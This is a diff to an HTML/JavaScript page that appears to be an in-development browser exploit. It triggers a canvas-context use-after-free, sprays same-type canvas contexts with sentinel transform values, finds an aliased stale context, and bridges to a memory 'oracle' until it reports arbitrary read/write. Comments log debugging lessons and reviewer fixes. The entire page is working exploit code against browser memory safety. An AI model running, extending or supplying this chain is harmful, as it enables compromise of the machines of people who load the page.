@@ -30,6 +30,15 @@
 <body>
 <div id="verdict" style="position:sticky;top:0;z-index:9;font:700 15px monospace;padding:.5rem;background:#fff4d6;color:#5a4300;border-bottom:2px solid #d7b34a">RUNNING</div>
 <pre id="out">p575b</pre>
+<!-- C2c: with cf=1 the canvas trigger runs SYNCHRONOUSLY during parse,
+     exactly like p553's document.write-era script — the early-load heap
+     state where the 768B same-type reclaim was measured. The F1 chain
+     then boots from DOMContentLoaded as usual. -->
+<script>
+if(/[?&]cf=1/.test(location.search)){
+  document.write('<script src="/p575b-canvasboot.js?cb='+Date.now()+'"><\/script>');
+}
+</script>
 </body>
 <script>
 'use strict';
@@ -48,6 +57,18 @@ var F=qint('f',1);
 var K=qint('k',1024), PW=qint('pw',80);
 var SCANN=qint('scan',16);   /* F3: 64K pages to scan around the canvas band */
 var STEP=qint('step',0x80);
+var SPRAY=qint('sp',80);     /* F2: same-type canvas spray count */
+
+/* ---- F-04 fix (reviewer A): sentinel constants HOISTED to top level so
+   phase3/phase4 can read them. WLO/WHI get set by the F2 flow (main or
+   canvasboot) before the bridge runs. ---- */
+var PAIRS=[[0x000D4321,0x00100000],[0x000D8765,0x00100001],
+           [0x000D1111,0x00100002],[0x000D2222,0x00100003],
+           [0x000D3333,0x00100004],[0x000D4444,0x00100005]];
+var SFV=[];for(var pi2=0;pi2<PAIRS.length;pi2++)SFV.push(pairToF64(PAIRS[pi2][0],PAIRS[pi2][1]));
+var NORM=[11.110011,22.220022,33.330033,44.440044,55.550055,66.660066];
+var WLO=0x000DCAFE,WHI=0x00100007;
+var useNorm=(qint('sn',1)===1);
 
 var SIZE=192, fired=false, faces=null;
 
@@ -56,7 +77,11 @@ function put64(u,o,x){for(var k=0;k<8;k++){u[o+k]=Number((x>>BigInt(8*k))&0xFFn)
 function put32(u,o,x){u[o]=x&0xFF;u[o+1]=(x>>>8)&0xFF;u[o+2]=(x>>>16)&0xFF;u[o+3]=(x>>>24)&0xFF;}
 function hex(x){return '0x'+x.toString(16);}
 
-/* ---- sentinel pair -> float64 Number with oracle-legible dwords ---- */
+/* ---- sentinel pair -> float64 Number with oracle-legible dwords ----
+   v2 (C2b lesson): hi32 in [0x00100000,0x0010FFFF] = tiny NORMAL float
+   (~2.2e-308..2.3e-308) — survives any FTZ/DAZ flush that would kill a
+   denormal, and both dwords stay <= 0x10FFFF so the oracle can read the
+   pair. lo32 = 0x000Dxxxx (from-part, < 0x10FFFF). */
 function pairToF64(lo32,hi32){
   var bbuf=new ArrayBuffer(8),u8=new Uint8Array(bbuf),f64=new Float64Array(bbuf);
   u8[0]=lo32&0xFF;u8[1]=(lo32>>>8)&0xFF;u8[2]=(lo32>>>16)&0xFF;u8[3]=(lo32>>>24)&0xFF;
@@ -78,11 +103,13 @@ b('BOOT-'+UID+',f='+F+',scan='+SCANN);
 
 var PREFAULT=qint('pf',12000);
 window.__pf=[];
-for(var pfi=0;pfi<PREFAULT;pfi++){var pb=new Uint8Array(new ArrayBuffer(SIZE));
-  pb[0x38]=0x00;pb[0x39]=0x10;pb[0x3A]=0x00;pb[0x3B]=0x00;
-  pb[0x3C]=0x00;pb[0x3D]=0x20;pb[0x3E]=0x00;pb[0x3F]=0x00;
-  window.__pf.push(pb);}
-b('PREFAULT-'+PREFAULT);
+function runPrefault(){
+  for(var pfi=0;pfi<PREFAULT;pfi++){var pb=new Uint8Array(new ArrayBuffer(SIZE));
+    pb[0x38]=0x00;pb[0x39]=0x10;pb[0x3A]=0x00;pb[0x3B]=0x00;
+    pb[0x3C]=0x00;pb[0x3D]=0x20;pb[0x3E]=0x00;pb[0x3F]=0x00;
+    window.__pf.push(pb);}
+  b('PREFAULT-'+PREFAULT);
+}
 
 function start(){
   var vf;try{vf=new FontFace('vf','local(Helvetica)',{unicodeRange:'U+0041'});}catch(e){b('NOVF');return;}
@@ -334,9 +361,15 @@ function phase(){
           return;
         }
 
-        /* F>=2: proceed to canvas */
         bs('F1-OK-lane-alive');
-        setTimeout(phase2,50);
+        if(qint('cf',0)===1){
+          /* C2b: canvas already ran; F1 just re-pinned the oracle lane —
+             go straight to the F3 bridge now that both lanes are live. */
+          if(F>=3){setTimeout(phase3,0);return;}
+          verd('ok','C2b F1-after-canvas BASE='+hex(BASE));
+          return;
+        }
+        setTimeout(phase2,0);
       },60);
     },60);
   },40);
@@ -350,6 +383,13 @@ var sprayCtx=[],retained=[];
 var aliasIdx=-1;
 
 function phase2(){
+  phase2CanvasOnly();
+  if(F===2&&aliasIdx>=0){verd('ok','F2 CHANNEL+ALIAS OK');return;}
+}
+function phase2CanvasOnly(){
+  /* F2-START fires before the canvas exists — the only safe pre-free
+     beacon. Everything from getContext(opts) to the spray end is a
+     no-yield window. */
   bs('F2-START');
 
   var canvas=document.createElement('canvas');
@@ -368,51 +408,107 @@ function phase2(){
   retained.push(canvasOuter,canvasInner);
 
   if(canvasOuter===canvasInner||!canvasInner){bs('F2-PATCHED');verd('bad','PATCHED');return;}
-  bs('F2-CTX-OK-getter='+getterFired);
+  /* NOTE: no bs() between here and the spray — the sync XHR yields to the
+     engine and lets a fresh default context reclaim the slot (identity
+     read = engine got there first). All F2 beacons are deferred to AFTER
+     the channel check. (C2b lesson, 2026-11-30.) */
 
-  /* sentinel: oracle-legible pair floats.
-     SA pair (lo,hi) = (0x000D4321, 0x00000000): float64 bits
-     00000000_000D4321 = denormal; both dwords <= 0x10FFFF. 6 distinct
-     sentinels so alias-match is unambiguous. */
-  var SPRAY=80;
-  var PAIRS=[[0x000D4321,0x00000000],[0x000D8765,0x00000001],
-             [0x000D1111,0x00000002],[0x000D2222,0x00000003],
-             [0x000D3333,0x00000004],[0x000D4444,0x00000005]];
-  var SFV=[];for(var pi=0;pi<PAIRS.length;pi++)SFV.push(pairToF64(PAIRS[pi][0],PAIRS[pi][1]));
+  /* sentinel v3 (C2c lesson, 21:55): the p553 original uses NORMAL floats
+     (11.110011 etc) and the channel reads them back perfectly — tiny
+     normals ~2.2e-308 never survived the 6 prior MISS loads, so the
+     setTransform store path flushes/canonicalizes them. New approach:
+     sentinel = NORMAL human floats like p553's. The ORACLE does not read
+     the float value; it reads the u32 PAIR at the sentinel's address
+     (from = lo32, to = hi32 of the bit pattern) — for a=11.110011 the
+     bits are 0x4026_383A_87E9_D1C4: from=0x87E9D1C4 (unreadable ceiling),
+     to=0x4026383A (unreadable). So the F3 bridge cannot aim AT the
+     sentinel slot itself. Instead: F3 scans for the sentinel via the
+     NEIGHBOR fields — e/f slots (55.550055: from=0x2C75C28F, to=0x404B
+     — still unreadable). FINAL BRIDGE DESIGN: after the alias is found,
+     WRITE the oracle-legible pair THROUGH the alias (setTransform with a
+     tiny-normal in ONE component is flushed only at STORE time — but the
+     store IS the write... if it flushes, the write primitive is dead).
+     DISCRIMINATOR first: write 2.2250738585072014e-308 (smallest normal)
+     via alias.setTransform and read it back via alias.getTransform. If
+     the round-trip preserves the tiny normal, the store path is clean
+     and the F2 MISS had a different cause; if it flushes to 0/identity,
+     the F3 bridge must plant the pair via a DIFFERENT canvas field
+     (lineDash array — setLineDash stores raw doubles into a Vector,
+     which the oracle can then read at the alias address). */
+  var SPRAYN=SPRAY;
+  /* PAIRS/SFV/NORM/WLO/WHI/useNorm are top-level now (F-04 fix) */
 
-  for(var i=0;i<SPRAY;i++){
+  for(var i=0;i<SPRAYN;i++){
     var c=document.createElement('canvas');c.width=1;c.height=1;
     var ctx=c.getContext('2d');
-    if(ctx){ctx.setTransform(SFV[0],SFV[1],SFV[2],SFV[3],SFV[4],SFV[5]);sprayCtx.push(ctx);retained.push(c,ctx);}
+    if(ctx){
+      if(useNorm){ctx.setTransform(NORM[0],NORM[1],NORM[2],NORM[3],NORM[4],NORM[5]);}
+      else{ctx.setTransform(SFV[0],SFV[1],SFV[2],SFV[3],SFV[4],SFV[5]);}
+      sprayCtx.push(ctx);retained.push(c,ctx);
+    }
   }
-  bs('F2-SPRAYED-n='+sprayCtx.length);
-
-  /* channel check: stale reads sentinel back (float compare on exact
-     denormal bit patterns via f64ToPair) */
+  /* F-02 fix (reviewer A): beacons deferred to AFTER the channel read —
+     a sync-XHR between spray and read pumps the run loop and can
+     reallocate. Values captured in locals first. */
+  var _gf=getterFired,_sn=sprayCtx.length;
+  /* channel check: compare BOTH sentinel families via bit-patterns */
   var m=null;
   try{m=canvasInner.getTransform();}catch(e){bs('F2-READ-ERR');verd('bad','READ ERR');return;}
   if(!m){bs('F2-READ-FAIL');verd('bad','READ FAIL');return;}
+  bs('F2-CTX-OK-getter='+_gf);
+  bs('F2-SPRAYED-n='+_sn+(useNorm?'-NORM':'-TINY'));
   var ma=f64ToPair(m.a),mb=f64ToPair(m.b);
-  var match=(ma[0]===PAIRS[0][0]&&ma[1]===PAIRS[0][1]&&mb[0]===PAIRS[1][0]&&mb[1]===PAIRS[1][1]);
-  bs('F2-CHANNEL-'+(match?'OK':'MISS-a='+m.a.toExponential(3)+',b='+m.b.toExponential(3)));
-  if(!match){verd('bad','NO RECLAIM');return;}
+  var matchTiny=(ma[0]===PAIRS[0][0]&&ma[1]===PAIRS[0][1]&&mb[0]===PAIRS[1][0]&&mb[1]===PAIRS[1][1]);
+  var matchNorm=(Math.abs(m.a-NORM[0])<1e-4&&Math.abs(m.b-NORM[1])<1e-4);
+  if(useNorm){
+    bs('F2-CHANNEL-'+(matchNorm?'OK-NORM':'MISS-a='+m.a.toExponential(3)+',b='+m.b.toExponential(3)));
+    if(matchNorm){
+      /* NORM channel works => spray geometry identical to p553. NOW the
+         flush discriminator: write a tiny-normal through the stale
+         wrapper and read it back. */
+      var TF=pairToF64(0x000D7777,0x00100006);
+      var tfw='ERR';
+      try{canvasInner.setTransform(TF,NORM[1],NORM[2],NORM[3],NORM[4],NORM[5]);
+        var tm=canvasInner.getTransform();
+        if(tm){var tma=f64ToPair(tm.a);tfw=(tma[0]===0x000D7777&&tma[1]===0x00100006)?'PRESERVED':'FLUSHED-'+tm.a.toExponential(3);}
+      }catch(e){tfw='THROW';}
+      bs('F2-TINYFLUSH-'+tfw);
+    }
+  }else{
+    bs('F2-CHANNEL-'+(matchTiny?'OK-TINY':'MISS-a='+m.a.toExponential(3)+',b='+m.b.toExponential(3)));
+  }
+  var anyMatch=(useNorm?matchNorm:matchTiny);
+  if(!anyMatch){
+    if(!matchNorm&&!useNorm){/* tiny miss with norm unknown — also emit norm check */}
+    verd('bad','NO RECLAIM');return;
+  }
 
-  /* write via stale (new sentinel pair) */
-  var WLO=0x000DCAFE,WHI=0x00000007;
+  /* write via stale (new sentinel pair) — when useNorm, keep the rest of
+     the matrix normal so the write is p553-class (a tiny a-value is the
+     bit under test only in the TINYFLUSH discriminator above) */
   var WF=pairToF64(WLO,WHI);
-  try{canvasInner.setTransform(WF,SFV[1],SFV[2],SFV[3],SFV[4],SFV[5]);}catch(e){bs('F2-WRITE-ERR');verd('bad','WRITE ERR');return;}
+  var writeVal=(useNorm?NORM[0]+0.5:WF);
+  try{canvasInner.setTransform(writeVal,(useNorm?NORM[1]:SFV[1]),(useNorm?NORM[2]:SFV[2]),(useNorm?NORM[3]:SFV[3]),(useNorm?NORM[4]:SFV[4]),(useNorm?NORM[5]:SFV[5]));}catch(e){bs('F2-WRITE-ERR');verd('bad','WRITE ERR');return;}
   var m2=null;try{m2=canvasInner.getTransform();}catch(e){}
   var wok=false;
-  if(m2){var w2=f64ToPair(m2.a);wok=(w2[0]===WLO&&w2[1]===WHI);}
+  if(m2){
+    if(useNorm){wok=(Math.abs(m2.a-(NORM[0]+0.5))<1e-4);}
+    else{var w2=f64ToPair(m2.a);wok=(w2[0]===WLO&&w2[1]===WHI);}
+  }
   bs('F2-WRITE-'+(wok?'OK':'MISS'));
 
   for(var j=0;j<sprayCtx.length;j++){
-    try{var sm=sprayCtx[j].getTransform();if(sm){var sa2=f64ToPair(sm.a);if(sa2[0]===WLO&&sa2[1]===WHI){aliasIdx=j;break;}}}catch(e){}
+    try{var sm=sprayCtx[j].getTransform();
+      if(sm){
+        if(useNorm){if(Math.abs(sm.a-(NORM[0]+0.5))<1e-4){aliasIdx=j;break;}}
+        else{var sa2=f64ToPair(sm.a);if(sa2[0]===WLO&&sa2[1]===WHI){aliasIdx=j;break;}}
+      }}catch(e){}
   }
   if(aliasIdx>=0){bs('F2-ALIAS-FOUND-idx='+aliasIdx+'-BIDIR-1');}
   else{bs('F2-ALIAS-NONE');verd('bad','ALIAS NONE');return;}
 
   if(F===2){verd('ok','F2 CHANNEL+ALIAS OK');return;}
+  /* F>=3 without cf: straight to the bridge */
   setTimeout(phase3,50);
 }
 
@@ -423,6 +519,18 @@ var aliasCtx=null,sentAddr=0n;
 
 function phase3(){
   bs('F3-START');
+  /* F-05 fix (reviewer A): in the cf=1 flow the canvas ran inside
+     canvasboot.js — consume its exported state here so the bridge
+     actually has the alias/SFV/WLO/WHI to work with. */
+  if(window.__p575bCanvas&&window.__p575bCanvasOK&&!aliasCtx){
+    var pc=window.__p575bCanvas;
+    sprayCtx=pc.sprayCtx;aliasIdx=pc.aliasIdx;aliasCtx=pc.aliasCtx;
+    if(pc.SFV&&pc.SFV.length===SFV.length){
+      for(var sfi=0;sfi<SFV.length;sfi++)SFV[sfi]=pc.SFV[sfi];
+    }
+    if(typeof pc.WLO==='number'){WLO=pc.WLO;WHI=pc.WHI;}
+    bs('F3-CB-STATE-alias='+aliasIdx);
+  }
   aliasCtx=sprayCtx[aliasIdx];
 
   /* The alias's a-field holds pair (WLO,WHI). Read it via oracle:
@@ -475,7 +583,7 @@ function phase3(){
   bs('F3-PTR-FOUND-addr='+hex(sentAddr));
 
   /* closed-loop: canvas writes a NEW pair at the same slot, oracle re-reads */
-  var NL=0x000DBEEF,NH=0x00000009;
+  var NL=0x000DBEEF,NH=0x00100009;
   var NF=pairToF64(NL,NH);
   try{aliasCtx.setTransform(NF,SFV[1],SFV[2],SFV[3],SFV[4],SFV[5]);}catch(e){bs('F3-W2-ERR');}
   window.__setR(sentAddr);
@@ -498,7 +606,7 @@ function phase4(){
   bs('F4-RD-PAIR-p1='+p1+',p2='+p2);
 
   /* write via canvas: new pair at a (transform slot), verify by oracle */
-  var XL=0x000D1357,XH=0x0000000B;
+  var XL=0x000D1357,XH=0x0010000B;
   var XF=pairToF64(XL,XH);
   try{aliasCtx.setTransform(XF,SFV[1],SFV[2],SFV[3],SFV[4],SFV[5]);}catch(e){bs('F4-WR-ERR');}
   window.__setR(sentAddr);
@@ -509,6 +617,18 @@ function phase4(){
   verd(wr?'ok':'bad','F4 '+(wr?'ARW DEMONSTRATED':'WRITE-VERIFY FAIL'));
 }
 
-if(document.readyState==='complete'||document.readyState==='interactive')setTimeout(start,0);
-else document.addEventListener('DOMContentLoaded',start);
+function boot(){
+  /* C2b/C2c (design §3): with cf=1 the canvas ran at PARSE TIME via
+     /p575b-canvasboot.js (early-load heap, p553 geometry); F1 boots now.
+     Prefault is deferred to here so the canvas trigger saw a clean heap. */
+  if(qint('cf',0)===1&&F>=2){
+    if(!window.__p575bCanvasOK){bs('F2-CANVAS-BOOT-MISSING');}
+    setTimeout(function(){runPrefault();start();},300);
+  }else{
+    runPrefault();
+    start();
+  }
+}
+if(document.readyState==='complete'||document.readyState==='interactive')setTimeout(boot,0);
+else document.addEventListener('DOMContentLoaded',boot);
 </script></body></html>
